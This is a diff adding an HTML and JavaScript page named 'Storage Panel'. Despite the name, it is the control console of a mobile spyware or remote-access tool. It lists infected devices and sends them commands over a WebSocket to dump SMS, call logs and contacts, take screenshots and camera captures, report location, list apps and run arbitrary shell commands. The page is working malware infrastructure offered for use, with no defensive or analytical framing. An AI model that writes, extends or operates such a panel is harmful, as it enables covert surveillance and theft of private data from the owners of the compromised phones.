@@ -1,0 +1,86 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Storage Panel</title>
+<style>
+body{background:#0f0f0f;color:#e5e5e5;font-family:system-ui,sans-serif;margin:0;padding:16px}
+h1{font-size:18px;margin:0 0 12px}
+#devices{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:12px}
+.dev{padding:8px 12px;border:1px solid #333;border-radius:8px;cursor:pointer;background:#181818}
+.dev.on{border-color:#2563eb}
+#logs{background:#141414;border:1px solid #222;border-radius:8px;padding:10px;height:55vh;overflow:auto;font-family:ui-monospace,monospace;font-size:12px;white-space:pre-wrap}
+.cmd{display:flex;gap:6px;margin-top:10px;flex-wrap:wrap}
+button{background:#2563eb;border:0;color:#fff;padding:8px 12px;border-radius:6px;cursor:pointer}
+input{background:#1c1c1c;border:1px solid #333;color:#eee;padding:8px;border-radius:6px}
+</style>
+</head>
+<body>
+<h1>Storage Panel</h1>
+<div id="devices"></div>
+<div id="logs"></div>
+<div class="cmd">
+  <button onclick="send('ping')">ping</button>
+  <button onclick="send('sms')">dump sms</button>
+  <button onclick="send('calls')">dump calls</button>
+  <button onclick="send('contacts')">contacts</button>
+  <button onclick="send('shot')">screenshot</button>
+  <button onclick="send('camera')">camera</button>
+  <button onclick="send('location')">location</button>
+  <button onclick="send('apps')">apps</button>
+  <input id="shell" placeholder="shell cmd">
+  <button onclick="sendShell()">shell</button>
+</div>
+<script>
+let uuid = null, ws = null;
+const logsEl = document.getElementById('logs');
+
+async function loadDevices() {
+    const r = await fetch('/api/devices');
+    const j = await r.json();
+    const el = document.getElementById('devices');
+    el.innerHTML = '';
+    for (const d of j.devices) {
+        const b = document.createElement('div');
+        b.className = 'dev' + (d.uuid === uuid ? ' on' : '');
+        b.textContent = `${d.name} ${d.online ? '🟢' : '⚫'}`;
+        b.onclick = () => selectDevice(d.uuid);
+        el.appendChild(b);
+    }
+}
+
+async function selectDevice(id) {
+    uuid = id;
+    if (ws) ws.close();
+    ws = new WebSocket((location.protocol === 'https:' ? 'wss://' : 'ws://') + location.host + '/ws');
+    ws.onopen = () => ws.send(JSON.stringify({ type: 'subscribe', uuid }));
+    ws.onmessage = ev => {
+        const m = JSON.parse(ev.data);
+        if (m.type === 'snapshot' && m.device) {
+            logsEl.textContent = (m.device.logs || []).map(l => (l.message || l)).join('\n');
+        } else if (m.type === 'log') {
+            logsEl.textContent += '\n' + m.log;
+            logsEl.scrollTop = logsEl.scrollHeight;
+        }
+    };
+    loadDevices();
+    const r = await fetch('/api/get-logs?uuid=' + encodeURIComponent(id));
+    const j = await r.json();
+    logsEl.textContent = (j.logs || []).map(e => e.message).join('\n');
+}
+
+function send(cmd, args = {}) {
+    if (!ws || !uuid) return;
+    ws.send(JSON.stringify({ type: 'command', uuid, cmd, args }));
+}
+function sendShell() {
+    const c = document.getElementById('shell').value.trim();
+    if (c) send('shell', { command: c });
+}
+
+loadDevices();
+setInterval(loadDevices, 5000);
+</script>
+</body>
+</html>
